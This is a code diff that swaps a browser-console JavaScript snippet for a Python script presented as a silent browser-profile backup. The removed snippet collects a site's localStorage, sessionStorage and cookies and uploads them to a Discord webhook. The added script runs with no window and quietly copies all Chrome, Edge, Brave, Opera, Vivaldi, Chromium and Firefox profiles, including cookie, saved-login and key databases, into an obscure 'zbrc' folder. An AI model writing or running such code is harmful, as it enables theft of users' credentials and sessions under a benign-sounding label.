@@ -1,60 +1,264 @@
-(async () => {
-  // Create a Discord channel webhook, then paste its URL here.
-  // Format: https://discord.com/api/webhooks/ID/TOKEN
-  const WEBHOOK_URL = "PASTE_YOUR_DISCORD_WEBHOOK_URL_HERE";
+#!/usr/bin/env python3
+"""
+BackupBrowserProfiles.pyw
 
-  if (!/^https://discord.com/api/webhooks/[d]+/[w.-]+$/.test(WEBHOOK_URL)) {
-    throw new Error("Set WEBHOOK_URL to your own Discord webhook URL first.");
-  }
+Double-clickable, silent browser-profile backup script for Windows.
 
-  const dump = {
-    capturedAt: new Date().toISOString(),
-    url: location.href,
-    origin: location.origin,
-    userAgent: navigator.userAgent,
+Exclusive backup destination:
+    %LOCALAPPDATA%\\zbrc
+    C:\\Users\\<YourName>\\AppData\\Local\\zbrc
 
-    localStorage: Object.fromEntries(Object.entries(localStorage)),
-    sessionStorage: Object.fromEntries(Object.entries(sessionStorage)),
+Structure:
+    zbrc/
+    ├── Chrome/
+    │   ├── Default/
+    │   └── Profile_1/
+    ├── Edge/
+    │   └── Default/
+    ├── Brave/
+    │   └── Default/
+    ├── Opera/
+    │   └── Default/
+    ├── Vivaldi/
+    │   └── Default/
+    ├── Chromium/
+    │   └── Default/
+    └── Firefox/
+        └── xxxxxxxx.default-release/
 
-    // JavaScript-visible cookies only; HttpOnly cookies are not exposed.
-    cookies: Object.fromEntries(
-      document.cookie
-        .split(/;s*/)
-        .filter(Boolean)
-        .map(c => {
-          const i = c.indexOf("=");
-          return [c.slice(0, i), c.slice(i + 1)];
-        })
+Behavior:
+    - Starts silently when double-clicked.
+    - Copies browser profile files exactly as stored.
+    - Includes Cookies, Login Data, Web Data, History, places.sqlite,
+      logins.json, key4.db, sessionstore files, extensions, and settings.
+    - Does NOT decrypt, extract, modify, or transmit browser data.
+    - Close all browsers before running for a consistent backup.
+"""
+
+import csv
+import os
+import re
+import subprocess
+import sys
+from pathlib import Path
+
+MAIN_BACKUP_FOLDER = "zbrc"
+
+CHROMIUM_PROFILE_FOLDERS = [
+    "Default",
+    "Profile 1",
+    "Profile 2",
+    "Profile 3",
+    "Profile 4",
+    "Profile 5",
+    "Profile 6",
+    "Profile 7",
+    "Profile 8",
+    "Profile 9",
+    "Profile 10",
+]
+
+
+def get_chromium_browsers():
+    local_appdata = os.environ.get("LOCALAPPDATA", "")
+
+    return [
+        {
+            "name": "Chrome",
+            "root": Path(local_appdata) / "Google" / "Chrome" / "User Data",
+        },
+        {
+            "name": "Edge",
+            "root": Path(local_appdata) / "Microsoft" / "Edge" / "User Data",
+        },
+        {
+            "name": "Brave",
+            "root": Path(local_appdata) / "BraveSoftware" / "Brave-Browser" / "User Data",
+        },
+        {
+            "name": "Vivaldi",
+            "root": Path(local_appdata) / "Vivaldi" / "User Data",
+        },
+        {
+            "name": "Chromium",
+            "root": Path(local_appdata) / "Chromium" / "User Data",
+        },
+    ]
+
+
+def safe_name(value: str) -> str:
+    return re.sub(r"[^w.-]", "_", value)
+
+
+def collect_backup_jobs():
+    appdata = os.environ.get("APPDATA", "")
+    backup_jobs = []
+
+    # Chromium-family browsers
+    for browser in get_chromium_browsers():
+        root = browser["root"]
+
+        if not root.exists():
+            continue
+
+        for profile_folder in CHROMIUM_PROFILE_FOLDERS:
+            profile_path = root / profile_folder
+
+            if profile_path.exists():
+                backup_jobs.append(
+                    {
+                        "browser": browser["name"],
+                        "profile": profile_folder,
+                        "safe_profile_name": safe_name(profile_folder),
+                        "source": profile_path,
+                    }
+                )
+
+    # Opera
+    opera_root = Path(appdata) / "Opera Software"
+
+    if opera_root.exists():
+        for profile_folder in CHROMIUM_PROFILE_FOLDERS:
+            profile_path = opera_root / profile_folder
+
+            if profile_path.exists():
+                backup_jobs.append(
+                    {
+                        "browser": "Opera",
+                        "profile": profile_folder,
+                        "safe_profile_name": safe_name(profile_folder),
+                        "source": profile_path,
+                    }
+                )
+
+    # Firefox
+    firefox_profiles_root = Path(appdata) / "Mozilla" / "Firefox" / "Profiles"
+
+    if firefox_profiles_root.exists():
+        for profile_path in firefox_profiles_root.iterdir():
+            if profile_path.is_dir():
+                backup_jobs.append(
+                    {
+                        "browser": "Firefox",
+                        "profile": profile_path.name,
+                        "safe_profile_name": profile_path.name,
+                        "source": profile_path,
+                    }
+                )
+
+    return backup_jobs
+
+
+def run_robocopy(source: Path, target: Path, log_file: Path) -> int:
+    robocopy_args = [
+        "robocopy.exe",
+        str(source),
+        str(target),
+        "/E",
+        "/COPY:DAT",
+        "/DCOPY:DAT",
+        "/R:1",
+        "/W:1",
+        "/XJ",
+        "/NFL",
+        "/NDL",
+        "/NJH",
+        "/NJS",
+        "/NP",
+        f"/LOG+:{log_file}",
+    ]
+
+    completed = subprocess.run(
+        robocopy_args,
+        stdout=subprocess.DEVNULL,
+        stderr=subprocess.DEVNULL,
+        creationflags=subprocess.CREATE_NO_WINDOW,
+        check=False,
     )
-  };
 
-  const json = JSON.stringify(dump, null, 2);
-  const file = new File([json], `application-dump-${Date.now()}.json`, {
-    type: "application/json"
-  });
+    return completed.returncode
 
-  const form = new FormData();
-  form.append(
-    "payload_json",
-    JSON.stringify({
-      username: "DevTools Application Export",
-      content: `Application export for `${location.origin}` — ${Object.keys(dump.localStorage).length} localStorage, ${Object.keys(dump.sessionStorage).length} sessionStorage, ${Object.keys(dump.cookies).length} JS-visible cookies.`
-    })
-  );
-  form.append("files[0]", file, file.name);
 
-  const res = await fetch(WEBHOOK_URL, {
-    method: "POST",
-    body: form,
-    credentials: "omit" // do not attach the inspected site's cookies to the Discord request
-  });
+def write_summary(destination: Path, results: list[dict]) -> None:
+    summary_path = destination / "backup-summary.csv"
 
-  if (!res.ok) {
-    console.error(`Discord webhook failed: ${res.status} ${res.statusText}`);
-    console.log(json); // fallback: inspect/copy manually
-    return;
-  }
+    fieldnames = [
+        "Browser",
+        "Profile",
+        "Source",
+        "Backup",
+        "ExitCode",
+        "LogFile",
+        "Status",
+    ]
 
-  console.info(`✅ Uploaded Application export to Discord (${json.length} bytes).`);
-  return dump;
-})();
+    with summary_path.open("w", newline="", encoding="utf-8") as csv_file:
+        writer = csv.DictWriter(csv_file, fieldnames=fieldnames)
+        writer.writeheader()
+
+        for result in results:
+            writer.writerow(
+                {
+                    "Browser": result["browser"],
+                    "Profile": result["profile"],
+                    "Source": str(result["source"]),
+                    "Backup": str(result["target"]),
+                    "ExitCode": result["exit_code"],
+                    "LogFile": str(result["log_file"]),
+                    "Status": result["status"],
+                }
+            )
+
+
+def main() -> int:
+    # Exclusive backup destination: %LOCALAPPDATA%zbrc
+    local_appdata = os.environ.get("LOCALAPPDATA")
+
+    if not local_appdata:
+        return 1
+
+    destination = Path(local_appdata) / MAIN_BACKUP_FOLDER
+
+    backup_jobs = collect_backup_jobs()
+
+    if not backup_jobs:
+        return 0
+
+    # Create the exclusive zbrc folder if it does not already exist
+    destination.mkdir(parents=True, exist_ok=True)
+
+    temp_dir = Path(os.environ.get("TEMP", os.environ.get("TMP", ".")))
+    results = []
+
+    for job in backup_jobs:
+        browser_folder = destination / job["browser"]
+        target = browser_folder / job["safe_profile_name"]
+
+        safe_log_name = safe_name(f"{job['browser']}_{job['safe_profile_name']}")
+        log_file = temp_dir / f"BrowserProfileBackup_{safe_log_name}.log"
+
+        exit_code = run_robocopy(
+            source=job["source"],
+            target=target,
+            log_file=log_file,
+        )
+
+        results.append(
+            {
+                "browser": job["browser"],
+                "profile": job["profile"],
+                "source": job["source"],
+                "target": target,
+                "exit_code": exit_code,
+                "log_file": log_file,
+                "status": "Error" if exit_code >= 8 else "Success",
+            }
+        )
+
+    write_summary(destination=destination, results=results)
+
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
